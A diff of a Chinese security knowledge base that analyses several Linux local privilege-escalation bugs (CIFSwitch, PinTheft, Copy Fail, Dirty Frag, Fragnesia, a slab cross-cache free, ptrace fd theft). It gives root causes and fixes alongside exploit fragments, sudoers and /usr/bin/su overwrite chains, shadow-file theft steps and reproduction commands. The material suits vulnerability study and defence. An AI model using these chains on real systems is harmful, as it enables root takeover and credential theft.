-    dprintf(sudoers_fd, "%s ALL=(ALL:ALL) NOPASSWD: ALL\n", SUDOERS_USER);
-}
-```
-
-### 伪造 description
-
-```text
-ver=0x2;host=example.com;ip4=127.0.0.1;sec=krb5;
-uid=0x0;creduid=0x0;pid=<pid>;upcall_target=app;user=root
-```
-
-## 7. 复现
-
-```bash
-# 前置检查
-command -v cifs.upcall && cifs.upcall -V 2>/dev/null
-grep -R "cifs.spnego" /etc/request-key.conf /etc/request-key.d 2>/dev/null
-unshare -Ur -m true
-
-# 运行 PoC
-cd "QVD-2026-29453 CIFSwitch"
-python3 exploit/exp.py
-```
-
-### 清理
-
-```bash
-sudo rm -f /etc/sudoers.d/cifs-upcall-poc-* \
-  /tmp/cifs_upcall_sudoers_evidence_*.txt \
-  /var/tmp/cifs_upcall_rootsh_*
-rm -rf /tmp/cifs-upcall-sudoers-poc-*/
-```
-
-## 8. 为什么这条链稳定
-
-| 特性 | 说明 |
-|------|------|
-| 不依赖内核地址 | 没有 KASLR / kernel ROP 需求 |
-| 不依赖内存破坏 | 不是 UAF / OOB / race |
-| 利用 root helper | 借系统合法的 `cifs.upcall` 提权 |
-| 关键路径可预检 | PoC 会检查 gcc / sudo / unshare / request-key 规则 |
-
-## Evidence
-
-记录: user/mount namespace 创建结果、bind mount 路径、cifs.upcall 日志、sudoers 写入结果、root shell 输出
-
-## MCP 工具映射
-
-| 攻击步骤 | MCP 工具 | 说明 |
-|---------|---------|------|
-| 知识检索 | `kb_router` | 按 CIFSwitch / cifs.upcall / NSS 信号搜索 |
-| 写分析笔记 | `workspace_write_text` | 记录提权过程 |
-
-## 参考资料
-
-| 来源 | 链接 |
-|------|------|
-| 漏洞披露原文 | https://heyitsas.im/posts/cifswitch/ |
-| 作者 PoC | https://github.com/manizada/CIFSwitch |
-| 上游修复 | https://github.com/torvalds/linux/commit/3da1fdf4efbc490041eb4f836bf596201203f8f2 |
-| 腾讯云通告 | https://cloud.tencent.com/developer/article/2676151 |
-| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/QVD-2026-29453%20CIFSwitch |
-
-
----
-## [general] RDS zcopy double-free + io_uring dangling struct page*：PinTheft 内核 LPE
-### RDS zcopy Double-Free + io_uring Dangling struct page: PinTheft Kernel LPE
-URL: https://ling71671.github.io/open-reverselab/kb/general/01-kernel/05-pintheft-io-uring-page-cache/
-Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/01-kernel/05-pintheft-io-uring-page-cache.md
-
-> 组合 RDS zerocopy 错误路径多释放与 io_uring 的 dangling struct page*，通过偷取 FOLL_PIN 1024 引用、释放页面并让 SUID binary 重占，实现页缓存污染写入 SHELL_ELF 提权。
-
-# RDS zcopy double-free + io_uring dangling struct page*：PinTheft 内核 LPE（QVD-2026-27616）
-
-## 1. 前置条件
-
-| 条件 | 说明 |
-|------|------|
-| `CONFIG_RDS` | 启用 RDS 协议族 |
-| `CONFIG_RDS_TCP` | 启用 RDS over TCP（通过 `SO_RDS_TRANSPORT=2` 自动加载） |
-| `CONFIG_IO_URING` | 启用 io_uring |
-| `io_uring_disabled=0` | 系统未禁用 io_uring |
-| 可读 SUID-root binary | `/usr/bin/su`、`/usr/bin/passwd` 等 |
-| x86_64 | 当前内嵌 SHELL_ELF 是 x86_64 ELF |
-
-注：条件基本限定在 Arch Linux 中，作者声明在其他发行版复现难度较大。
-
-## 2. 根因：RDS zerocopy 错误路径多释放 + io_uring  dangling struct page*
-
-### 第一层：RDS zerocopy 错误路径多释放
-
-`rds_message_zcopy_from_user()` 逐页 pin 用户页。如果后续页面 fault，错误路径先 `put_page()` 已 pin 的页面，然后 `rds_message_purge()` 又根据残留的 `op_nents / sg entries` 再走一次 `__free_page()`。
-
-```c
-/*
- * Bug: rds_message_zcopy_from_user() pins user pages via GUP (FOLL_GET) one
- * at a time. If a later page faults, the error path put_page()s the already
- * pinned pages, then rds_message_purge() __free_page()s them again because
- * op_mmp_znotifier was NULLed but op_nents/sg entries were left intact.
- */
-```
-
-每次失败的 `sendmsg()` 从第一个页面上偷走一个引用。
-
-### 第二层：FOLL_PIN 1024 引用偏移
-
-`IORING_REGISTER_BUFFERS` 通过 `FOLL_PIN` 固定用户页，refcount 增加 1024（`GUP_PIN_COUNTING_BIAS`）。PoC 让 RDS 失败路径跑 1024 次，偷走全部 pin refs。
-
-### 第三层：munmap 让页面干净释放
-
-页面最后只剩 PTE mapping 那一个正常引用，`munmap(buf, PAGE_SIZE)` 走正常释放路径。页面干净进入 PCP，但 io_uring 的 bvec 数组仍保存着原来的 `struct page *`。
-
-### 第四层：IORING_OP_READ_FIXED 通过 dangling 指针写入
-
-```c
-/*
- * io_uring keeps the raw struct page* in its bvec array with no liveness
- * checks. After the page is reclaimed as page cache for a suid binary,
- * READ_FIXED writes our payload into it through that dangling pointer.
- */
-```
-
-## 3. 完整攻击链
-
-```
-非特权用户
-  → mmap 两页匿名内存，第二页设为 PROT_NONE guard
-  → io_uring REGISTER_BUFFERS（FOLL_PIN +1024）
-  → IORING_REGISTER_CLONE_BUFFERS（ring2 + daemon 持有 clone）
-  → RDS MSG_ZEROCOPY sendmsg 失败 1024 次（偷走 pin refs）
-  → posix_fadvise(DONTNEED) 驱逐目标 SUID binary 的 page cache
-  → drain PCP + munmap(buf)（目标页释放到 PCP 顶部）
-  → pread(target)（SUID binary 的 page cache 重占同一物理页）
-  → IORING_OP_READ_FIXED（通过 dangling struct page* 写入 SHELL_ELF）
-  → 校验 page cache 是否被污染
-  → execl(target, target, (char *)NULL) → root shell
-```
-
-## 4. PoC 关键设计
-
-| 设计点 | 作用 |
-|--------|------|
-| `FOLL_PIN` 1024 bias | 明确「要偷多少次」目标 |
-| `PROT_NONE` guard page | 稳定触发 RDS zcopy 的后续页面 fault |
-| `IORING_REGISTER_CLONE_BUFFERS` | 阻止 ring cleanup 正常 unpin 破坏重用页面 |
-| daemon 持有 ring2 fd | 让 clone buffer 生命周期跨过主利用流程 |
-| `sched_setaffinity(0)` | 固定 CPU，配合 PCP LIFO 提高同页重占概率 |
-| PCP drain | 清理 per-CPU page list，让目标页更容易被下次分配拿到 |
-| `posix_fadvise(..., DONTNEED)` | 先驱逐目标 SUID 的 page cache |
-| overwrite 后再验证 | 避免直接执行未成功污染的目标 |
-| `MAX_RETRIES = 5` | 页面重占失败时自动重试 |
-
-## 5. 复现
-
-```bash
-# 检查前置条件
-zgrep -E "CONFIG_RDS|CONFIG_RDS_TCP|CONFIG_IO_URING" /proc/config.gz 2>/dev/null
-cat /proc/sys/kernel/io_uring_disabled 2>/dev/null
-
-# 编译
-cd "QVD-2026-27616 PinTheft/exploit"
-gcc -O2 -Wall -Wextra -o exp exp.c
-
-# 运行
-./exp
-```
-
-### 预期输出
-
-```text
-[*] pinned to CPU 0
-[+] found suid target: /usr/bin/su
-[*] backing up /usr/bin/su → /tmp/.backup_su_<pid>
-[*] stealing 1024 refcounts...
-[+] page freed to top of PCP — io_uring retains dangling struct page*
-[*] submitting IORING_OP_READ_FIXED to overwrite page cache...
-[+] verification PASSED — page cache overwritten with SHELL_ELF
-[+] executing /usr/bin/su...
-```
-
-### 清理
-
-```bash
-# 按 PoC 输出的恢复命令
-sudo cp /tmp/.backup_su_<pid> /usr/bin/su && sudo chmod u+s /usr/bin/su
-pkill -f "sleep 99999"
-```
-
-## Evidence
-
-记录: 内核版本、CONFIG 检查、refcount 偷取次数、page cache 校验结果、root shell 输出
-
-## MCP 工具映射
-
-| 攻击步骤 | MCP 工具 | 说明 |
-|---------|---------|------|
-| 知识检索 | `kb_router` | 按 io_uring / RDS / page cache 信号搜索 |
-| 写分析笔记 | `workspace_write_text` | 记录复现过程 |
-
-## 参考资料
-
-| 来源 | 链接 |
-|------|------|
-| 本仓库 PoC | `QVD-2026-27616 PinTheft/exploit/exp.c` |
-| Linux io_uring UAPI | `include/uapi/linux/io_uring.h` |
-| Linux RDS UAPI | `include/uapi/linux/rds.h` |
-| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/QVD-2026-27616%20PinTheft |
-
-
----
 ## [general] Electron ASAR 解包与跨进程 IPC 边界逆向
 ### Electron ASAR Unpacking and Inter-Process IPC Boundary Reverse Engineering
 URL: https://ling71671.github.io/open-reverselab/kb/general/applications/01-electron-asar-ipc/
@@ -48265,6 +47294,977 @@ def v8_double_to_state_value(d: float) -> int:
 
 
 [... content truncated for size ...]
+
+
+---
+## [general] Linux 内核 Page-Cache 写入家族：Copy Fail / Dirty Frag / Fragnesia
+### Linux Kernel Page-Cache Write Family: Copy Fail / Dirty Frag / Fragnesia
+URL: https://ling71671.github.io/open-reverselab/kb/general/kernel/01-page-cache-write-family/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/kernel/01-page-cache-write-family.md
+
+> 深度分析 4 个基于 splice/vmsplice 零拷贝的 Linux 内核提权漏洞：Copy Fail、Dirty Frag (ESP/RxRPC) 和 Fragnesia，覆盖根因、利用链与受影响发行版对比。
+
+# Linux 内核 Page-Cache 写入家族：Copy Fail / Dirty Frag / Fragnesia
+
+## 1. 家族成员
+
+| 漏洞 | CVE | 入口 | 写入单位 | 核心机制 |
+|------|-----|------|----------|---------|
+| Copy Fail | CVE-2026-31431 | AF_ALG `authencesn` | 4 字节 | `algif_aead` in-place 优化 + authencesn HMAC 前解密 |
+| Dirty Frag (ESP) | CVE-2026-43284 | xfrm-ESP / ESP-in-UDP | 4 字节 | UDP splice frag 未标记 SKBFL_SHARED_FRAG → ESP no-COW |
+| Dirty Frag (RxRPC) | CVE-2026-43500 | RxRPC / rxkad | 8 字节 | vmsplice 页缓存 → RxRPC 解密路径原地写入 |
+| Fragnesia | CVE-2026-46300 | ESP-in-TCP / TCP coalesce | 逐字节可控 | TCP ULP `espintcp` + AES-GCM keystream |
+
+### 共同特征
+
+1. **splice / vmsplice 零拷贝**把只读文件的页缓存页送入内核协议栈
+2. **协议解密路径做原地写入**（in-place decrypt），误把共享页缓存当私有缓冲区
+3. **HMAC 验证失败后不回滚** — 写入已完成，包被丢弃，但副作用保留
+4. **不改磁盘** — 只改页缓存，`stat` / 包管理器看不出来
+5. **不需要竞态条件** — 直线型逻辑漏洞
+
+## 2. Copy Fail（CVE-2026-31431）
+
+### 三层根因
+
+**第一层：algif_aead 的 in-place 优化（2017 年引入）**
+
+```c
+// 有漏洞：src == dst，输出 SGL 和输入 SGL 相同
+aead_request_set_crypt(&areq->cra_u.aead_req,
+    rsgl_src,                                    // RX SGL（输入）
+    areq->first_rsgl.sgl.sgt.sgl, used, ctx->iv); // 同一个 RX SGL（输出）
+```
+
+`splice()` 把文件页缓存送进 AF_ALG socket → scatterlist 持有页缓存页面直接引用。in-place 模式下输出 SGL 包含输入 SGL 的全部页面（包括 Tag 页）。
+
+**第二层：authencesn 在 HMAC 前原地解密**
+
+```c
+scatterwalk_map_and_copy(tmp, dst, 0, 8, 0);              // 读 AAD 前 8 字节
+scatterwalk_map_and_copy(tmp, dst, 4, 4, 1);              // seqno_hi 写入 dst[4..7]
+scatterwalk_map_and_copy(tmp+1, dst, assoclen+cryptlen, 4, 1); // ← 越界写！
+```
+
+`assoclen + cryptlen` 偏移处写 4 字节。正常在接收缓冲区内部，但 in-place 时落在页缓存上。
+
+**第三层：两层叠加**
+
+```
+scatterwalk_map_and_copy 遍历输出 SGL
+    → 走到 sg_chain 链接的 Tag 页面（来自文件页缓存）
+    → kmap_local_page 映射 /usr/bin/su 的页缓存
+    → seqno_lo 4 字节直接写入 /usr/bin/su .text 段
+    → HMAC 验证失败，recvmsg() 返回错误
+    → 4 字节已留在页缓存
+```
+
+### 利用流程
+
+```python
+import socket, os, zlib
+
+a = socket.socket(38, 5, 0)   # AF_ALG, SOCK_SEQPACKET
+a.bind(("aead", "authencesn(hmac(sha256),cbc(aes))"))
+
+# 设置密钥和认证标签大小
+v(h, 1, d('0800010000000010' + '0'*64))  # 16 字节零密钥
+v(h, 5, None, 4)                         # ALG_SET_AEAD_AUTHSIZE = 4
+
+# splice 文件页缓存 → AF_ALG socket
+r, w = os.pipe()
+os.splice(f, w, o, offset_src=0)     # 文件 → pipe
+os.splice(r, u.fileno(), o)           # pipe → AF_ALG socket
+
+# 构造消息控制 seqno_lo 的值
+u.sendmsg([b"A"*4 + payload_chunk], [cmsg], 32768)
+
+# 触发写入
+try: u.recv(8+t)
+except: 0
+```
+
+**Payload**：zlib 压缩的 160 字节最小 ELF：
+```
+setuid(0) → execve("/bin/sh", NULL, NULL) → exit(0)
+```
+
+以 4 字节为单位逐块写入 `/usr/bin/su` 的 `.text` 段。
+
+## 3. Dirty Frag ESP（CVE-2026-43284）
+
+### 漏洞调用链
+
+```
+BPF / 用户态
+  → unshare(CLONE_NEWUSER | CLONE_NEWNET)
+  → NETLINK_XFRM 注册 ESP-in-UDP SA
+  → 将 4 字节 payload 写入 XFRMA_REPLAY_ESN_VAL.seq_hi
+  → splice(/usr/bin/su → pipe → UDP socket)
+  → ESP input 误走 no-COW in-place decrypt
+  → authencesn 将 seq_hi 作为 4 字节写入 page cache
+  → 重复 48 次覆盖 /usr/bin/su 前 192 字节
+  → execve /usr/bin/su → root shell
+```
+
+### 核心：UDP datagram append 未标记 SKBFL_SHARED_FRAG
+
+```c
+// 修复前：有 frags 但没有 frag_list → 直接 skip_cow
+} else if (!skb_has_frag_list(skb)) {
+    nfrags = skb_shinfo(skb)->nr_frags;
+    nfrags++;
+    goto skip_cow;  // ← 跳过 COW！
+}
+
+// 修复后：新增 shared-frag 检测
+} else if (!skb_has_frag_list(skb) &&
+           !skb_has_shared_frag(skb)) {   // ← 新增
+    ...
+    goto skip_cow;
+}
+```
+
+TCP 路径会标记 `SKBFL_SHARED_FRAG`，UDP 路径没有 → ESP input 误判为私有 skb → 跳过 `skb_cow_data()`。
+
+## 4. Dirty Frag RxRPC（CVE-2026-43500）
+
+### 离线搜索可控写入
+
+RxRPC/rxkad 路径一次写 8 字节，但写入内容是解密结果。PoC 在用户态模拟内核 `fcrypt` 逻辑，搜索 session key 使得解密结果恰好是目标格式：
+
+```c
+// 三次重叠写把 root:x:0:0 改成 root::0:0
+int off_a = 4, off_b = 6, off_c = 8;
+
+// 检查函数
+fc_check_pa_nullok()   // chars 4-5 = "::"
+fc_check_pb_nullok()   // chars 6-7 = "0:"
+fc_check_pc_nullok()   // chars 8-15 = "0:GGGGGG:"
+```
+
+写入 `/etc/passwd` 后 PAM `nullok` 接受空密码 → `su -` → root shell。
+
+### Wrapper 分发逻辑
+
+```c
+// 默认策略：先打 /usr/bin/su，失败 fallback 到 rxrpc/rxkad
+rc = su_lpe_main(new_argc, co_argv);           // ESP 路径
+if (!su_already_patched()) {
+    rc = rxrpc_lpe_main(new_argc, co_argv);    // RxRPC 路径
+    for (int i = 0; !passwd_already_patched() && i < 3; i++)
+        rc = rxrpc_lpe_main(new_argc, co_argv);
+}
+```
+
+## 5. Fragnesia（CVE-2026-46300）
+
+### AES-GCM 逐字节可控写入
+
+Fragnesia 通过 ESP-in-TCP + AES-GCM keystream 实现逐字节精确替换：
+
+```c
+// 构建 keystream 首字节查找表
+for (nonce = 0; nonce <= 0xffff && count < 256; nonce++) {
+    store_be32(iv + 4, nonce);
+    b = aes_gcm_stream0_byte(alg_fd, iv);
+    if (!stream0_have[b]) {
+        stream0_have[b] = true;
+        stream0_nonce[b] = (uint16_t)nonce;
+        count++;
+    }
+}
+
+// 每字节写入
+for (idx = 0; idx < desired_len; idx++) {
+    current = read_byte_at(target_file, off);
+    need_stream = current ^ desired[idx];       // 需要的 keystream 字节
+    choose_iv_for_stream0(need_stream);          // 选择对应 nonce
+    run_trigger_pair();                           // 触发一次 ESP-in-TCP splice
+}
+```
+
+`cipher_byte = plain_byte XOR stream_byte` → 只要控制 stream_byte，就能把任意 current 变成 desired。
+
+### 攻击链路
+
+```
+非特权用户
+  → unshare(CLONE_NEWUSER) 映射当前用户为 namespace root
+  → unshare(CLONE_NEWNET) 创建独立网络命名空间
+  → NETLINK_XFRM 注册 ESP-in-TCP state
+  → receiver 监听 ::1:5556，延迟启用 TCP_ULP espintcp
+  → sender 发送 ESP-in-TCP prefix
+  → splice(/usr/bin/su) 把只读文件页缓存引入 TCP skb frag
+  → espintcp / XFRM / AES-GCM 路径原地变换 skb frag
+  → 逐字节污染 /usr/bin/su 的 page cache
+  → page cache 开头 192 字节变成 shell_elf
+  → execve("/usr/bin/su", NULL, NULL) → root shell
+```
+
+## 6. 四种利用路径对比
+
+| 维度 | Copy Fail | Dirty Frag (ESP) | Dirty Frag (RxRPC) | Fragnesia |
+|------|-----------|-----------------|-------------------|-----------|
+| 入口 | AF_ALG `authencesn` | XFRM ESP-in-UDP | RxRPC/rxkad | ESP-in-TCP |
+| 写入单位 | 4 字节固定 | 4 字节固定 | 8 字节变换 | 逐字节可控 |
+| 目标 | `/usr/bin/su` | `/usr/bin/su` | `/etc/passwd` | `/usr/bin/su` |
+| 内核配置 | `CONFIG_CRYPTO_USER_API_AEAD` | `CONFIG_XFRM` + ESP | `CONFIG_RXGK` | XFRM + ESP-in-TCP |
+| 前置条件 | user namespace | user + net namespace | user + net namespace | user + net namespace |
+
+## 7. 受影响发行版
+
+| 发行版 | Copy Fail | Dirty Frag ESP | Dirty Frag RxRPC | Fragnesia |
+|--------|-----------|---------------|-----------------|-----------|
+| Ubuntu 22.04 / 24.04 | 受影响 | 受影响 | 可能受限 | AppArmor 可能限制 |
+| Debian 12 | 受影响 | 受影响 | 不受影响 | 不受影响 |
+| RHEL 8/9/10 | 受影响 | 受影响 | 受影响 | 受影响 |
+| Fedora | 受影响 | 受影响 | 受影响 | 受影响 |
+| Arch | 受影响 | 受影响 | 受影响 | 受影响 |
+
+## 8. 复现（Copy Fail 最快路径）
+
+```bash
+# 检查 AF_ALG 可用
+python3 -c "import socket; socket.socket(38,5,0); print('VULNERABLE')"
+
+# 运行 PoC（需要 CONFIG_CRYPTO_USER_API_AEAD）
+cd "CVE-2026-31431 Copy Fail"
+python3 exploit/exp.py
+# 成功后: # id → uid=0(root)
+```
+
+### Dirty Frag ESP 复现
+
+```bash
+cd "CVE-2026-43284 Dirty Frag/exploit"
+gcc -O2 -Wall -o dirtyfrag-exp exp.c
+./dirtyfrag-exp
+# 成功后: # id → uid=0(root)
+```
+
+### Fragnesia 复现
+
+```bash
+cd "CVE-2026-46300 Fragnesia/exploit"
+gcc -O2 -Wall -Wextra -static exp.c -o fragnesia_exp
+./fragnesia_exp
+# 成功后 execve /usr/bin/su → root shell
+```
+
+## 9. Exit Code 语义
+
+| Exit Code | 含义 |
+|-----------|------|
+| 0 | 提权成功 |
+| 1 | 前置条件失败 |
+| 2 | 页缓存污染失败 |
+
+## Evidence
+
+记录: 内核版本、CONFIG 检查结果、dmesg 输出、提权前后 `id` 输出、目标文件 page cache 校验
+
+## MCP 工具映射
+
+| 攻击步骤 | MCP 工具 | 说明 |
+|---------|---------|------|
+| 知识检索 | `kb_router` | 按内核提权 / page-cache 信号搜索 |
+| 环境检查 | 手动 `grep /boot/config-*` | 确认内核配置 |
+| 写分析笔记 | `workspace_write_text` | 记录内核版本和配置检查结果 |
+
+## 参考资料
+
+| 来源 | 链接 |
+|------|------|
+| Copy Fail 官网 | https://copy.fail |
+| Copy Fail PoC | https://github.com/theori-io/copy-fail-CVE-2026-31431 |
+| Dirty Frag PoC | https://github.com/V4bel/dirtyfrag |
+| Red Hat RHSB-2026-003 | https://access.redhat.com/security/vulnerabilities/RHSB-2026-003 |
+| NVD CVE-2026-31431 | https://nvd.nist.gov/vuln/detail/CVE-2026-31431 |
+| NVD CVE-2026-43284 | https://nvd.nist.gov/vuln/detail/CVE-2026-43284 |
+| NVD CVE-2026-43500 | https://nvd.nist.gov/vuln/detail/CVE-2026-43500 |
+| NVD CVE-2026-46300 | https://nvd.nist.gov/vuln/detail/CVE-2026-46300 |
+| CISA KEV CVE-2026-31431 | https://www.cisa.gov/known-exploited-vulnerabilities-catalog |
+| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab (Copy Fail / Dirty Frag / Fragnesia) |
+
+
+---
+## [general] Slab 跨缓存释放：KFENCE 精确大小报告导致 SKB head 释放到错误缓存
+### Slab Cross-Cache Free: KFENCE Exact Size Report Frees SKB Head into Wrong Cache
+URL: https://ling71671.github.io/open-reverselab/kb/general/kernel/02-slab-cross-cache/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/kernel/02-slab-cross-cache.md
+
+> 分析 KFENCE 的 kfence_ksize 返回精确大小如何破坏 skb_kfree_head 启发式路由，触发 kmalloc-1k 对象被释放到 skb_small_head_cache，通过 BPF_PROG_TEST_RUN 稳定复现 SLUB 损坏。
+
+# Slab 跨缓存释放：KFENCE 精确大小报告导致 SKB head 释放到错误缓存（CVE-2026-31429）
+
+## 1. 受影响版本
+
+```
+6.3   ≤ kernel < 6.6.136
+6.7   ≤ kernel < 6.12.82
+6.13  ≤ kernel < 6.18.23
+6.19  ≤ kernel < 6.19.13
+7.0-rc1 ≤ kernel ≤ 7.0-rc7
+```
+
+漏洞由 `bf9f1baa279f`（*"net: add dedicated kmem_cache for typical/small skb->head"*）在 6.3 内核中引入。修复提交：`0f42e3f4fe2a`。
+
+## 2. 前置条件
+
+| 条件 | 说明 |
+|------|------|
+| `CONFIG_KFENCE=y` | 必须启用（Ubuntu / Arch / Fedora 默认开启） |
+| `CONFIG_BPF_SYSCALL=y` | 大多数发行版默认开启 |
+| `CONFIG_SLUB_DEBUG=y` | 可选，观察 `warn_free_bad_obj` |
+| `CONFIG_STACKDEPOT=y` | 可选，观察完整内核 splat 级联 |
+
+## 3. 根因：KFENCE 精确大小打破启发式假设
+
+`skb_small_head_cache` 使用非 2 的幂大小（704 字节）以避让通用 kmalloc 桶。`skb_kfree_head()` 通过启发式路由释放：
+
+```c
+// 修复前
+static void skb_kfree_head(void *head, unsigned int end_offset) {
+    if (end_offset == SKB_SMALL_HEAD_HEADROOM)
+        kmem_cache_free(net_hotdata.skb_small_head_cache, head);
+    else
+        kfree(head);
+}
+```
+
+正常 slab 语义下安全：`ksize()` 返回桶大小（704→1024），永远不会等于 `SKB_SMALL_HEAD_CACHE_SIZE`。
+
+**KFENCE 例外**：`kfence_ksize()` 返回**精确请求大小**而非桶大小。
+
+### 调用链
+
+```
+BPF_PROG_TEST_RUN (syscall 321, cmd=10)
+  → bpf_prog_test_run_skb()
+    → bpf_test_init()
+      → kzalloc(704, GFP_USER)   ← KFENCE 拦截，对象来自 kmalloc-1k
+        → slab_build_skb(data, NULL, 704)
+          → ksize(data) → kfence_ksize() → 返回 704（精确！）
+          → skb_end_offset = 704 - 320 = 384 = SKB_SMALL_HEAD_HEADROOM  ← 错误匹配!
+
+[释放路径:]
+  → skb_release_data()
+    → skb_free_head()
+      → skb_kfree_head(head, skb->end)
+        → (end_offset == SKB_SMALL_HEAD_HEADROOM) == TRUE
+          → kmem_cache_free(skb_small_head_cache, head)  ← 错误！来自 kmalloc-1k！
+            → warn_free_bad_obj() → SLUB 损坏
+```
+
+### x86_64 关键数值
+
+```
+SKB_SMALL_HEAD_CACHE_SIZE  = 704 bytes
+sizeof(skb_shared_info)    = 320 bytes
+SKB_SMALL_HEAD_HEADROOM    = 704 - 320 = 384
+```
+
+当 KFENCE 拦截 704 字节的 `kzalloc()` 时，`kfence_ksize()` 精确返回 704。算术产生 `skb_end_offset = 384 = SKB_SMALL_HEAD_HEADROOM`，满足错误释放条件。
+
+### 修复
+
+```c
+// 修复后：始终通用 kfree
+static void skb_kfree_head(void *head, unsigned int end_offset) {
+    kfree(head);  // 对两种来源都安全
+}
+```
+
+## 4. PoC 分析
+
+```c
+// 3 条 BPF 指令，类型 BPF_PROG_TYPE_SCHED_CLS
+static uint8_t bpf_prog_bytes[] = {
+    0x18, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // ld_imm64 r0, 0
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x95, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // exit
+};
+
+// 284 字节 Syzkaller 衍生的包数据，使 bpf_test_init 内部 kzalloc 请求大小 = 704
+for (int i = 0; i < 50; i++)
+    bpf_run(fd, syz_data, 284, 4, 4);
+```
+
+KFENCE 是概率性的，多次运行通常可在 KFENCE pool 耗尽前成功。
+
+## 5. 复现
+
+```bash
+# 检查 KFENCE
+grep CONFIG_KFENCE /boot/config-$(uname -r)
+
+# 编译 PoC
+cd exploit && gcc -O2 -o cve-2026-31429-poc exp.c
+
+# 运行（需 root）
+sudo ./cve-2026-31429-poc
+
+# 检查 dmesg
+dmesg | grep -E "warn_free_bad_obj|Wrong slab cache"
+```
+
+### 预期 dmesg 输出
+
+```
+[ 3065.322990] kmem_cache_free(skbuff_small_head, ffff888186d6e000):
+                object belongs to different cache kmalloc-1k
+[ 3065.323005] WARNING: mm/slub.c:6258 at warn_free_bad_obj+0x91/0xc0
+[ 3065.323247] Call Trace:
+[ 3065.323267]  skb_free_head+0x1ec/0x290
+[ 3065.323308]  bpf_prog_test_run_skb+0x14f8/0x3410
+[ 3065.323510]  __sys_bpf+0x769/0x4b60
+```
+
+每次触发产生 4 次连续的 kernel splat：`warn_free_bad_obj` → `depot_fetch_stack` → `stack_depot_print` × 2。
+
+## 6. 为什么难以发现
+
+| 因素 | 说明 |
+|------|------|
+| KFENCE 概率性 | 统计采样，并非每次分配都被拦截 |
+| 精确大小匹配 | 请求大小必须恰好等于 704 字节 |
+| 唯一路径 | `bpf_test_init` 是唯一通过 kzalloc 分配 704 字节的路径 |
+| 静默数据损坏 | 无 `CONFIG_SLUB_DEBUG` 时可能导致无法诊断的内核崩溃 |
+
+## 攻击链
+
+```
+1. 确认目标内核版本受影响，且启用了 KFENCE / BPF prog test run 路径
+2. 构造会进入 bpf_prog_test_run_skb 的 BPF 触发程序
+3. 让 skb head 以 704 字节路径分配，命中 KFENCE 精确大小报告
+4. __ksize 返回精确请求大小而非 slab cache 大小，破坏 skb head cache 推断
+5. skb_free_head 按错误 cache 释放对象 → warn_free_bad_obj / cross-cache free
+6. 通过 dmesg splat 与调用栈确认触发点；无调试配置时关注异常崩溃或静默损坏
+7. 对比修复内核，确认 __ksize/KFENCE 路径不再导致错误 cache 释放
+```
+
+## Evidence
+
+记录: 内核版本、KFENCE 配置、dmesg splat 完整输出、BPF 程序触发轮次
+
+## MCP 工具映射
+
+| 攻击步骤 | MCP 工具 | 说明 |
+|---------|---------|------|
+| 知识检索 | `kb_router` | 按内核 slab / KFENCE 信号搜索 |
+| 写分析笔记 | `workspace_write_text` | 记录 dmesg 输出 |
+
+## 参考资料
+
+| 来源 | 链接 |
+|------|------|
+| Blue Dragon Security PoC | https://github.com/bluedragonsecurity/CVE-2026-31429-POC |
+| 主线补丁 | https://git.kernel.org/stable/c/0f42e3f4fe2a58394e37241d02d9ca6ab7b7d516 |
+| NVD | https://nvd.nist.gov/vuln/detail/CVE-2026-31429 |
+| poc-lab 源 | https://github.com/Unclecheng-li/poc-lab/tree/main/CVE-2026-31429%20Slab%20Cross-Cache |
+
+
+---
+## [general] 内核 FD Theft：mm-NULL ptrace check bypass
+### Kernel FD Theft: mm-NULL ptrace Check Bypass
+URL: https://ling71671.github.io/open-reverselab/kb/general/kernel/03-mm-null-ptrace-bypass/
+Source: https://github.com/LING71671/open-reverselab/blob/main/kb/general/techniques/kernel/03-mm-null-ptrace-bypass.md
+
+> 分析 do_exit() 中 exit_mm 与 exit_files 之间的 mm-NULL 窗口，利用 pidfd_getfd 在 ptrace 检查被绕过时复制已退出进程的敏感 fd，实现 /etc/shadow 和 SSH host key 的窃取。
+
+# 内核 FD Theft：mm-NULL ptrace check bypass（CVE-2026-46333）
+
+## 1. 受影响版本
+
+修复提交 `31e62c2ebbfd`（2026-05-14）之前的内核。PoC README 标注：everything in stable as of 2026-05-14。
+
+### 已确认环境
+
+Raspberry Pi OS Bookworm 6.12.75、Debian 13、Ubuntu 22.04 / 24.04 / 26.04、Arch、CentOS 9。
+
+## 2. 前置条件
+
+| 条件 | 说明 |
+|------|------|
+| `pidfd_open` | syscall 434（x86_64） |
+| `pidfd_getfd` | syscall 438（x86_64） |
+| SUID 目标 | `ssh-keysign` 或 `/usr/bin/chage` 等 |
+| 目标持有敏感 fd | 先以高权限打开 root-only 文件，再降权或退出 |
+
+## 3. 根因：do_exit() 中 mm-NULL 窗口
+
+`pidfd_getfd()` 底层走 `__ptrace_may_access()` 权限检查。`do_exit()` 中 `exit_mm()` 先执行（`task->mm = NULL`），`exit_files()` 后执行（fd table 关闭）。在 mm-NULL 窗口内，旧版 `__ptrace_may_access()` 跳过 dumpable 检查 → 普通用户可复制退出进程的 fd。
+
+```
+do_exit()
+  ├─ exit_mm()       // task->mm = NULL → dumpable 检查被绕过
+  │    ↑
+  │    │  这里 fd table 仍然存在
+  │    │  pidfd_getfd() 可以成功
+  │    ↓
+  └─ exit_files()    // 关闭文件描述符
+```
+
+### 为什么能读 root-only 文件
+
+Linux 文件权限检查在 `open()` 阶段。目标 SUID 程序以 root 打开 `/etc/shadow` 后得到已授权的 `struct file`。`pidfd_getfd()` 复制的是**已打开 fd 的副本** — 后面 `read()` 不走路径权限检查。
+
+## 4. 调用链
+
+```
+非特权用户
+    → fork 目标 SUID 程序（ssh-keysign / chage）
+        → 程序以 root 打开 /etc/shadow 或 SSH host key
+        → 程序降权（setuid / permanently_set_uid）
+        → 程序退出（exit）
+    → 父进程 pidfd_open(child)
+    → 目标进入退出窗口
+        → exit_mm() 完成：task->mm = NULL（dumpable 检查被绕过）
+        → exit_files() 尚未执行：敏感 fd 仍打开
